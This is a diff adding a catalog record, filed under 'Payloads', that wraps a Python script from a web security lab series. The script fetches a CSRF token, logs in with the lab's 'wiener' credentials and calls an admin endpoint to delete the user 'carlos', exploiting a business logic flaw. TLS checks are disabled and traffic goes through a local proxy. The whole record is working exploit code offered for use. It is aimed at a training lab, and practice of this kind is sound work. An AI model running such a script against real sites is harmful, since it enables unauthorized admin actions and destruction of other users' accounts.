@@ -1,0 +1,19 @@
+id: wsa/business-logic-vulnerabilities/lab-09/business-logic-flaw-lab-09.py
+title: business-logic-flaw-lab-09.py
+category: Payloads
+tool: null
+vuln_class: Business Logic Vulnerabilities
+tags:
+- wsa
+- business-logic-vulnerabilities
+- python
+source_repo: Web-Security-Academy-Series
+source_path: business-logic-vulnerabilities/lab-09/business-logic-flaw-lab-09.py
+source_url: https://gitlab.com/LinuxUser255/Web-Security-Academy-Series/-/blob/main/business-logic-vulnerabilities/lab-09/business-logic-flaw-lab-09.py
+source_license: GPL-3.0-or-later
+upstream_hash: d1af048009996d77d193051f4030e5525737a98756f89ef6f5572324a01e895d
+ingest_hash: 37385c658fa40c5c666b82223546c2a7395af22742d421b7fa9fa4a5de1d93bf
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: "# business-logic-flaw-lab-09.py\n\n```python\n#!/usr/bin/env python3\n\nimport requests\nimport sys\nimport urllib3\nfrom bs4 import BeautifulSoup\nimport re \n\nurllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)\n\nproxies = {'http': 'http://127.0.0.1:8080', 'https': 'http://127.0.0.1:8080'}\n\ndef get_csrf_token(s, url):\n    r = s.get(url, verify=False, proxies=proxies)\n    soup = BeautifulSoup(r.text, 'html.parser')\n    csrf = soup.find(\"input\", {\"name\": \"csrf\"})[\"value\"]\n    return csrf\n\ndef delete_carlos(s, url):\n\n    # Retrieve the CSRF token\n    login_url = url + \"/login\"\n    csrf_token = get_csrf_token(s, login_url)\n\n    # Login as the wiener user\n    print(\"(+) Logging in as the wiener user...\")\n    data_login = {\"username\": \"wiener\", \"password\": \"peter\", \"csrf\": csrf_token}\n\n    r = s.post(login_url, data=data_login, allow_redirects=False, verify=False, proxies=proxies)\n\n    # Delete Carlos user\n    delete_carlos_url = url + \"/admin/delete?username=carlos\"\n    r = s.get(delete_carlos_url, verify=False, proxies=proxies)\n    res = r.text\n    if \"Congratulations\" in res:\n        print(\"(+) Successfully deleted the Carlos user!\")\n    else:\n        print(\"(-) Could not delete the Carlos user.\")\n        sys.exit(-1)\n\ndef main():\n    if len(sys.argv) != 2:\n        print(\"(+) Usage: %s <url>\" % sys.argv[0])\n        print(\"(+) Example: %s www.example.com\" % sys.argv[0])\n        sys.exit(-1)\n\n    s = requests.Session()\n    url = sys.argv[1]\n    delete_carlos(s, url)\n\nif __name__ == \"__main__\":\n    main()\n```"
